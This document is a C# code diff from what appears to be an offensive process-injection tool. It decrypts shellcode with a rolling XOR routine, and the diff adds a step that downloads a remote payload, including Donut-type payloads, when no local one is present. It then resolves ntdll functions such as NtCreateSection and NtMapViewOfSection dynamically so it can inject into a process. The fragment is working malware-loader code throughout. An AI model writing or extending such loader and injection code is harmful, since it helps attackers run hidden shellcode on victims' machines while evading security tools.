@@ -46,18 +46,22 @@ namespace Injection
         [UnmanagedFunctionPointer(CallingConvention.StdCall)]
         public delegate IntPtr OpenProcessDelegate(uint processAccess, bool bInheritHandle, int processId);
         
-        private byte[] payload;
         public override void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
         {
             this.payload = CustomDecoder.DecryptRollingXORMultiSeed(encryptedPayload.shellcode, encryptedPayload.ivSeed);
         }
         public override void run()
         {
-            if (this.payload == null || this.payload.Length == 0)
+            if (this.payload == null || this.payload.Length == 0 || this.payloadType == "donut")
             {
-                Console.WriteLine("Error: Buffer is empty.");
-                return;
+                if (!DownloadPayload())
+                {
+                    return;
+                }
+                this.payload = GetDecodedPayload();
             }
+
+            Console.WriteLine("Starting injection using Ntdll functions");
             IntPtr hNtCreateSection = CoreDInvoke.GetNativeFunctionPointer("ntdll.dll", "NtCreateSection");
             NtCreateSectionDelegate NtCreateSection = (NtCreateSectionDelegate)Marshal.GetDelegateForFunctionPointer(hNtCreateSection, typeof(NtCreateSectionDelegate));
             IntPtr hNtMapViewOfSection = CoreDInvoke.GetNativeFunctionPointer("ntdll.dll", "NtMapViewOfSection");
